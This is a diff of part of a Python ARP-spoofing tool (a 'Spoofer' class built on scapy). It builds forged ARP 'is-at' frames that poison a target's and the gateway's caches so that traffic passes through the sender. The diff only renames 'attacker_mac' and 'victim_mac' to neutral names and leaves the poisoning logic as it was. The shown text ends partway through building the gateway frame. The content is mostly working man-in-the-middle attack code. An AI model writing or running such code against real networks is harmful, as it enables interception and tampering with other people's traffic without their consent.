@@ -54,24 +54,24 @@ class Spoofer:
         self._stop = threading.Event()
 
         # resolve targets
-        self.attacker_mac = get_if_hwaddr(self.iface)
-        self.victim_mac = resolve_mac(self.target_ip, self.iface)
+        self.this_mac = get_if_hwaddr(self.iface)
+        self.target_mac = resolve_mac(self.target_ip, self.iface)
         self.gateway_mac = resolve_mac(self.gateway_ip, self.iface)
 
     def _build_arp_frames(self, poison: bool = True) -> list[Packet]:
         # use real values if poison is false
-        victim_hwsrc = self.attacker_mac if poison else self.gateway_mac
-        gateway_hwsrc = self.attacker_mac if poison else self.victim_mac
+        victim_hwsrc = self.this_mac if poison else self.gateway_mac
+        gateway_hwsrc = self.this_mac if poison else self.target_mac
 
         # builds raw ethernet frames with an ARP "is-at" (op) payload
         # psrc= src protocol addr (IP addr)
         # hwsrc= src hardware addr (MAC addr) .. the rest are self-explanatory
-        victim_frame = Ether(src=victim_hwsrc, dst=self.victim_mac) / ARP(
+        victim_frame = Ether(src=victim_hwsrc, dst=self.target_mac) / ARP(
             op=ARP_IS_AT,
             psrc=self.gateway_ip,
             hwsrc=victim_hwsrc,
             pdst=self.target_ip,
-            hwdst=self.victim_mac,
+            hwdst=self.target_mac,
         )
         gateway_frame = Ether(src=gateway_hwsrc, dst=self.gateway_mac) / ARP(
             op=ARP_IS_AT,
